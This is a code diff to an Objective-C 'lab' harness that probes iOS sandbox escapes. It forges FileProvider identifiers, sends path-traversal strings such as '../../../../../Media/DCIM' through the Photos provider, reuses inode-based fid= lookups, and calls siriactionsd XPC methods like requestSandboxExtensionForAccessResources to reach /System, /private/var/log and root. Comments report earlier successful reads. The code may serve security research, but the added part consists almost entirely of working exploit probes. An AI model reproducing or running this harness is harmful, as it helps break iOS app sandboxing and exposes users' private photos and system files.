@@ -209,6 +209,20 @@ static void wq_lab_traversal(NSMutableArray<NSString *> *lines, CFAbsoluteTime d
                    @"com.apple.mobileslideshow.PhotosFileProvider", @"",
                    @"../../../../../Library", @"/private/var/mobile/Library");
     }
+    // Below Media: the provider's sandbox covers the Media subtree, so its
+    // children should resolve through the same door — the app uses these for
+    // DCIM and PhotoData, and the fid route cannot reach them (Media's own
+    // inode is refused).
+    if (CFAbsoluteTimeGetCurrent() <= deadline) {
+        wq_lab_try(lines, @"Photos ../../../../../Media/DCIM",
+                   @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+                   @"../../../../../Media/DCIM", @"/private/var/mobile/Media/DCIM");
+    }
+    if (CFAbsoluteTimeGetCurrent() <= deadline) {
+        wq_lab_try(lines, @"Photos ../../../../../Media/PhotoData",
+                   @"com.apple.mobileslideshow.PhotosFileProvider", @"",
+                   @"../../../../../Media/PhotoData", @"/private/var/mobile/Media/PhotoData");
+    }
 }
 
 // The domain segment of the forged identifier. WQ Files always sends an empty
@@ -403,9 +417,27 @@ static void wq_lab_higher(NSMutableArray<NSString *> *lines, CFAbsoluteTime dead
             continue;
         }
         wq_lab_emit(lines, @"INFO lstat %@ ino=%llu", path, st.st_ino);
-        wq_lab_try(lines, [NSString stringWithFormat:@"fid=%llu %@", st.st_ino, path],
-                   @"com.apple.FileProvider.LocalStorage", @"",
-                   [NSString stringWithFormat:@"fid=%llu", st.st_ino], path);
+        // Resolve directly and compare: inode numbers collide across volumes
+        // (an earlier run had lstat /private/var/db at ino 30 while fid=30
+        // answered /private/var/mobile/Library/Application Support), so a HIT
+        // whose resolved path is not the probed one is a collision, not a
+        // grant of the probed path.
+        NSString *resolved = nil;
+        NSString *resolveError = nil;
+        int64_t handle = wq_hotdog_lab_resolve_item(@"com.apple.FileProvider.LocalStorage", @"",
+                                                    [NSString stringWithFormat:@"fid=%llu", st.st_ino],
+                                                    &resolved, &resolveError);
+        if (handle < 0) {
+            wq_lab_emit(lines, @"MISS fid=%llu %@ (%@)", st.st_ino, path, resolveError ?: @"code");
+            if (resolveError.length) wq_lab_emit(lines, @"INFO   reason: %@", resolveError);
+        } else if (resolved.length && [resolved isEqualToString:path]) {
+            wq_lab_report(lines, [NSString stringWithFormat:@"fid=%llu %@", st.st_ino, path],
+                          handle, resolved, path);
+        } else {
+            wq_lab_emit(lines, @"MISMATCH fid=%llu: expected %@, the daemon answered %@ (inode collision across volumes)",
+                        st.st_ino, path, resolved ?: @"?");
+            wq_hotdog_lab_release(handle);
+        }
     }
 }
 
@@ -483,7 +515,31 @@ static void wq_lab_container_manager(NSMutableArray<NSString *> *lines)
 static void wq_lab_plain(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
 {
     wq_lab_emit(lines, @"== plain bookmark probes ==");
-    NSArray<NSString *> *paths = @[@"/private/var/mobile/Containers",
+    NSArray<NSString *> *paths = @[
+                                   // The plain route reached /System/Library on
+                                   // iOS 27 (LaunchDaemons, LaunchAgents,
+                                   // Frameworks, Cryptexes): map how much of
+                                   // the system volume it covers. The new
+                                   // probes come first — if the time budget
+                                   // runs out, the known results are the ones
+                                   // that can be spared.
+                                   @"/System",
+                                   @"/System/Library",
+                                   @"/System/Library/PrivateFrameworks",
+                                   @"/System/Library/CoreServices",
+                                   @"/System/Library/Caches",
+                                   @"/System/Library/Fonts",
+                                   @"/System/Library/Audio",
+                                   @"/System/Library/ExtensionKit",
+                                   @"/Library",
+                                   @"/var",
+                                   @"/etc",
+                                   @"/bin",
+                                   @"/sbin",
+                                   @"/opt",
+                                   @"/usr/sbin",
+                                   // Known from earlier runs, re-probed:
+                                   @"/private/var/mobile/Containers",
                                    @"/private/var/mobile",
                                    @"/private/var/mobile/Library/Preferences",
                                    @"/private/var/db/MobileInstallation",
@@ -588,6 +644,72 @@ static void wq_lab_mach(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadli
     }
 }
 
+// One probe of the daemon's full XPC interface, reported.
+static void wq_lab_xpc_probe(NSMutableArray<NSString *> *lines, NSString *what,
+                             NSString *selector, NSArray *args, CFAbsoluteTime deadline)
+{
+    if (CFAbsoluteTimeGetCurrent() > deadline) {
+        wq_lab_emit(lines, @"INFO xpc probes stopped (time budget)");
+        return;
+    }
+    NSInteger arity = 0;
+    NSString *error = nil;
+    NSString *detail = wq_hotdog_lab_xpc_call(selector, args, &arity, &error);
+    if (detail) {
+        wq_lab_emit(lines, @"HIT xpc %@ (%@)", what, detail);
+    } else {
+        wq_lab_emit(lines, @"MISS xpc %@ (%@)", what, error ?: @"no reply");
+    }
+}
+
+// The daemon's other XPC methods. The protocol the app loads from the
+// VoiceShortcuts framework carries 79 methods, not just the two the app uses;
+// dmaynor's research lists the path-bearing ones. siriactionsd runs with its
+// own (broader) entitlements, so a method like resolveFilePath: or
+// requestSandboxExtensionForAccessResources: might grant paths the
+// FileProvider namespace cannot reach — the "above the mobile tree" question
+// from the other side of the daemon. The reply-block arities are unknown, so
+// wq_hotdog_lab_xpc_call tries them; the first clean reply wins.
+static void wq_lab_xpc_methods(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== the daemon's other XPC methods ==");
+    CFAbsoluteTime budget = MIN(deadline, CFAbsoluteTimeGetCurrent() + 65.0);
+    NSArray<NSString *> *targets = @[@"/private/var/mobile/Library",   // control
+                                     @"/private/var/log",
+                                     @"/System/Library/Frameworks",
+                                     @"/"];
+    for (NSString *path in targets) {
+        if (CFAbsoluteTimeGetCurrent() > budget) {
+            wq_lab_emit(lines, @"INFO xpc targets stopped (time budget)");
+            break;
+        }
+        wq_lab_xpc_probe(lines, [@"resolveFilePath " stringByAppendingString:path],
+                         @"resolveFilePath:workflowID:completion:", @[path, @"wqlab"], budget);
+    }
+    for (NSString *path in targets) {
+        if (CFAbsoluteTimeGetCurrent() > budget) break;
+        wq_lab_xpc_probe(lines, [@"createBookmark " stringByAppendingString:path],
+                         @"createBookmarkWithBookmarkableString:path:workflowID:completion:",
+                         @[path, path, @"wqlab"], budget);
+    }
+    wq_lab_xpc_probe(lines, @"createBookmarkWithURL /System/Library/Frameworks",
+                     @"createBookmarkWithURL:workflowID:completion:",
+                     @[[NSURL fileURLWithPath:@"/System/Library/Frameworks"], @"wqlab"], budget);
+    wq_lab_xpc_probe(lines, @"sandboxExtension array",
+                     @"requestSandboxExtensionForAccessResources:completion:",
+                     @[@[@"/private/var/log", @"/System/Library/Frameworks"]], budget);
+    wq_lab_xpc_probe(lines, @"sandboxExtension single",
+                     @"requestSandboxExtensionForAccessResources:completion:",
+                     @[@"/private/var/log"], budget);
+    wq_lab_xpc_probe(lines, @"podcasts database URL",
+                     @"getSiriPodcastsDatabaseURLWithCompletion:", @[], budget);
+    wq_lab_xpc_probe(lines, @"trigger state /private/var/log",
+                     @"checkTriggerStateWithKeyPath:completion:", @[@"/private/var/log"], budget);
+    wq_lab_xpc_probe(lines, @"trigger state /System/Library/Frameworks",
+                     @"checkTriggerStateWithKeyPath:completion:",
+                     @[@"/System/Library/Frameworks"], budget);
+}
+
 #pragma mark - run
 
 NSString *wq_lab_run(NSString **outError)
@@ -612,6 +734,7 @@ NSString *wq_lab_run(NSString **outError)
         wq_lab_higher(lines, deadline);
         wq_lab_item_forms(lines, deadline);
     }
+    wq_lab_xpc_methods(lines, deadline);
     wq_lab_plain(lines, deadline);
     wq_lab_container_manager(lines);
     wq_lab_mach(lines, deadline);
